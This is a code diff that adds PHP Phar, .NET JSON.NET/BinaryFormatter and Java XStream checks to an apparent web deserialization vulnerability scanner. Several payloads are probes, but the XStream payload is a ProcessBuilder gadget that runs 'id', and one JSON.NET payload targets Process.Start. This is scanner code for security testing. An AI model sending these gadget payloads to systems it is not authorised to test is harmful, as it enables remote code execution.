@@ -335,6 +335,9 @@ class DeserScanner:
             self._check_node_serialize(url, session, params, results),
             self._check_yaml_deser(url, session, params, results),
             self._check_ruby_marshal(url, session, params, results),
+            self._check_php_phar(url, session, params, results),
+            self._check_dotnet_json(url, session, params, results),
+            self._check_java_xstream(url, session, params, results),
         ]
 
         await asyncio.gather(*tasks, return_exceptions=True)
@@ -1210,3 +1213,262 @@ class DeserScanner:
 
         except Exception as exc:
             logger.debug(f"[DESER][Ruby] Error scanning {url}: {exc}")
+
+    # ──────────────────────────────────────────────────────────────────
+    # PHP Phar Deserialization (phar:// wrapper)
+    # ──────────────────────────────────────────────────────────────────
+
+    PHAR_ERRORS: List[re.Pattern] = [
+        re.compile(r'phar error', re.I),
+        re.compile(r'RecursiveDirectoryIterator', re.I),
+        re.compile(r'PharData', re.I),
+        re.compile(r'Phar::mapPhar', re.I),
+        re.compile(r'is not a valid phar', re.I),
+        re.compile(r'phar:\/\/', re.I),
+        re.compile(r'UnexpectedValueException.*phar', re.I),
+        re.compile(r'__wakeup', re.I),
+    ]
+
+    async def _check_php_phar(
+        self, url: str, session: aiohttp.ClientSession,
+        params: Dict[str, List[str]], results: List[DeserResult],
+    ):
+        """Test PHP Phar deserialization via phar:// stream wrapper.
+
+        If file-related functions (file_exists, is_dir, fopen, etc.) process
+        user input, injecting phar:// triggers deserialization of the Phar's
+        metadata, even on non-.phar files (polyglot JPEG/Phar).
+        """
+        try:
+            phar_payloads = [
+                ("phar_basic", "phar://test.phar/test"),
+                ("phar_jpg", "phar://uploads/avatar.jpg/test"),
+                ("phar_relative", "phar://../uploads/test.phar"),
+                ("phar_encoded", "phar%3A%2F%2Ftest.phar%2Ftest"),
+                ("phar_null", "phar://test.phar\x00.jpg"),
+            ]
+
+            # File-related parameter names more likely to trigger
+            file_params = {'file', 'path', 'filename', 'img', 'image', 'src',
+                           'source', 'include', 'dir', 'document', 'folder',
+                           'template', 'page', 'load', 'read', 'fetch'}
+
+            # Prioritize file-related params
+            sorted_params = sorted(
+                params.keys(),
+                key=lambda p: 0 if p.lower() in file_params else 1,
+            )
+
+            for pname in sorted_params[:4]:
+                for payload_name, payload in phar_payloads:
+                    test_url = self._build_url_with_param(url, pname, payload, params)
+                    resp = await self._safe_request(session, "GET", test_url)
+                    if not resp:
+                        continue
+
+                    body, status, elapsed = resp
+                    matches = self._match_patterns(body, self.PHAR_ERRORS)
+                    if matches:
+                        evidence_pat = next(
+                            (p for p in self.PHAR_ERRORS if p.search(body)),
+                            self.PHAR_ERRORS[0],
+                        )
+                        results.append(DeserResult(
+                            url=url,
+                            technique="php_phar",
+                            injection_point="parameter",
+                            payload_used=f"param '{pname}' = {payload_name}",
+                            evidence=self._extract_evidence(body, evidence_pat),
+                            confidence=min(0.60 + 0.15 * len(matches), 0.90),
+                        ))
+                        logger.warning(f"[DESER][Phar] Param '{pname}' triggered phar error @ {url}")
+                        return  # One finding per URL is enough
+
+            # Also try POST body
+            for payload_name, payload in phar_payloads[:2]:
+                for ct in ["application/x-www-form-urlencoded"]:
+                    resp = await self._safe_request(
+                        session, "POST", url,
+                        headers={"Content-Type": ct},
+                        data=f"file={quote(payload)}",
+                    )
+                    if not resp:
+                        continue
+                    body, status, elapsed = resp
+                    matches = self._match_patterns(body, self.PHAR_ERRORS)
+                    if matches:
+                        evidence_pat = next(
+                            (p for p in self.PHAR_ERRORS if p.search(body)),
+                            self.PHAR_ERRORS[0],
+                        )
+                        results.append(DeserResult(
+                            url=url,
+                            technique="php_phar",
+                            injection_point="body",
+                            payload_used=f"POST file={payload_name}",
+                            evidence=self._extract_evidence(body, evidence_pat),
+                            confidence=min(0.55 + 0.15 * len(matches), 0.85),
+                        ))
+                        return
+
+        except Exception as exc:
+            logger.debug(f"[DESER][Phar] Error scanning {url}: {exc}")
+
+    # ──────────────────────────────────────────────────────────────────
+    # .NET JSON.NET TypeNameHandling + BinaryFormatter
+    # ──────────────────────────────────────────────────────────────────
+
+    DOTNET_JSON_ERRORS: List[re.Pattern] = [
+        re.compile(r'Newtonsoft\.Json\.JsonSerializationException', re.I),
+        re.compile(r'TypeNameHandling', re.I),
+        re.compile(r'System\.Runtime\.Serialization', re.I),
+        re.compile(r'BinaryFormatter', re.I),
+        re.compile(r'ObjectStateFormatter', re.I),
+        re.compile(r'SerializationException', re.I),
+        re.compile(r'\$type.*System\.', re.I),
+        re.compile(r'Type.*is not resolved', re.I),
+        re.compile(r'JsonReaderException', re.I),
+    ]
+
+    async def _check_dotnet_json(
+        self, url: str, session: aiohttp.ClientSession,
+        params: Dict[str, List[str]], results: List[DeserResult],
+    ):
+        """Test .NET JSON.NET TypeNameHandling.Auto and BinaryFormatter deserialization.
+
+        JSON.NET with TypeNameHandling.Auto allows $type key to instantiate
+        arbitrary types. BinaryFormatter uses AAEAAAD base64 magic.
+        """
+        try:
+            # JSON.NET $type injection payloads
+            json_payloads = [
+                ("jsonnet_objectdataprovider", '{"$type":"System.Windows.Data.ObjectDataProvider, PresentationFramework","ObjectInstance":{"$type":"System.Diagnostics.Process, System"},"MethodName":"Start"}'),
+                ("jsonnet_typeconfuse", '{"$type":"System.Data.DataSet, System.Data","Tables":[{"TableName":"test"}]}'),
+                ("jsonnet_identity", '{"$type":"System.Security.Principal.WindowsIdentity, mscorlib","System.Security.ClaimsIdentity.actor":"test"}'),
+                ("jsonnet_probe", '{"$type":"System.String, mscorlib","$value":"deser_probe"}'),
+            ]
+
+            # BinaryFormatter magic (AAEAAAD) base64 payloads
+            bf_magic = base64.b64encode(bytes.fromhex("00010000")).decode()  # minimal header
+            bf_payloads = [
+                ("binaryformatter_probe", "AAEAAAD/////"),  # truncated .NET binary
+            ]
+
+            # Test JSON body with $type
+            for payload_name, payload in json_payloads:
+                resp = await self._safe_request(
+                    session, "POST", url,
+                    headers={"Content-Type": "application/json"},
+                    data=payload,
+                )
+                if not resp:
+                    continue
+                body, status, elapsed = resp
+                matches = self._match_patterns(body, self.DOTNET_JSON_ERRORS)
+                if matches:
+                    evidence_pat = next(
+                        (p for p in self.DOTNET_JSON_ERRORS if p.search(body)),
+                        self.DOTNET_JSON_ERRORS[0],
+                    )
+                    results.append(DeserResult(
+                        url=url,
+                        technique="dotnet_json_typename",
+                        injection_point="body",
+                        payload_used=payload_name,
+                        evidence=self._extract_evidence(body, evidence_pat),
+                        confidence=min(0.65 + 0.15 * len(matches), 0.95),
+                    ))
+                    logger.warning(f"[DESER][.NET JSON] TypeNameHandling detected @ {url}")
+                    return
+
+            # Test BinaryFormatter in parameters
+            for pname in list(params.keys())[:3]:
+                for payload_name, payload in bf_payloads:
+                    test_url = self._build_url_with_param(url, pname, payload, params)
+                    resp = await self._safe_request(session, "GET", test_url)
+                    if not resp:
+                        continue
+                    body, status, elapsed = resp
+                    matches = self._match_patterns(body, self.DOTNET_JSON_ERRORS)
+                    if matches:
+                        evidence_pat = next(
+                            (p for p in self.DOTNET_JSON_ERRORS if p.search(body)),
+                            self.DOTNET_JSON_ERRORS[0],
+                        )
+                        results.append(DeserResult(
+                            url=url,
+                            technique="dotnet_binaryformatter",
+                            injection_point="parameter",
+                            payload_used=f"param '{pname}' = {payload_name}",
+                            evidence=self._extract_evidence(body, evidence_pat),
+                            confidence=min(0.55 + 0.15 * len(matches), 0.85),
+                        ))
+                        return
+
+        except Exception as exc:
+            logger.debug(f"[DESER][.NET JSON] Error scanning {url}: {exc}")
+
+    # ──────────────────────────────────────────────────────────────────
+    # Java XStream Deserialization
+    # ──────────────────────────────────────────────────────────────────
+
+    XSTREAM_ERRORS: List[re.Pattern] = [
+        re.compile(r'com\.thoughtworks\.xstream', re.I),
+        re.compile(r'XStreamException', re.I),
+        re.compile(r'CannotResolveClassException', re.I),
+        re.compile(r'ConversionException', re.I),
+        re.compile(r'No such type', re.I),
+        re.compile(r'ForbiddenClassException', re.I),
+    ]
+
+    async def _check_java_xstream(
+        self, url: str, session: aiohttp.ClientSession,
+        params: Dict[str, List[str]], results: List[DeserResult],
+    ):
+        """Test Java XStream XML deserialization.
+
+        XStream deserializes XML into Java objects. Gadgets use
+        <sorted-set>, <dynamic-proxy>, <java.util.PriorityQueue> etc.
+        """
+        try:
+            xstream_payloads = [
+                ("xstream_sorted_set", '<sorted-set><string>test</string><dynamic-proxy><interface>java.lang.Comparable</interface><handler class="java.beans.EventHandler"><target class="java.lang.ProcessBuilder"><command><string>id</string></command></target><action>start</action></handler></dynamic-proxy></sorted-set>'),
+                ("xstream_contact", '<contact><name>test</name></contact>'),
+                ("xstream_probe", '<object-stream><string>deser_probe</string></object-stream>'),
+            ]
+
+            xml_cts = [
+                "application/xml",
+                "text/xml",
+                "application/x-www-form-urlencoded",
+            ]
+
+            for payload_name, payload in xstream_payloads:
+                for ct in xml_cts[:2]:  # Try XML content types
+                    resp = await self._safe_request(
+                        session, "POST", url,
+                        headers={"Content-Type": ct},
+                        data=payload,
+                    )
+                    if not resp:
+                        continue
+                    body, status, elapsed = resp
+                    matches = self._match_patterns(body, self.XSTREAM_ERRORS + JAVA_DESER_ERRORS)
+                    if matches:
+                        evidence_pat = next(
+                            (p for p in self.XSTREAM_ERRORS + JAVA_DESER_ERRORS if p.search(body)),
+                            self.XSTREAM_ERRORS[0],
+                        )
+                        results.append(DeserResult(
+                            url=url,
+                            technique="java_xstream",
+                            injection_point="body",
+                            payload_used=f"{payload_name} (CT: {ct})",
+                            evidence=self._extract_evidence(body, evidence_pat),
+                            confidence=min(0.60 + 0.15 * len(matches), 0.90),
+                        ))
+                        logger.warning(f"[DESER][XStream] XML deser detected @ {url}")
+                        return
+
+        except Exception as exc:
+            logger.debug(f"[DESER][XStream] Error scanning {url}: {exc}")
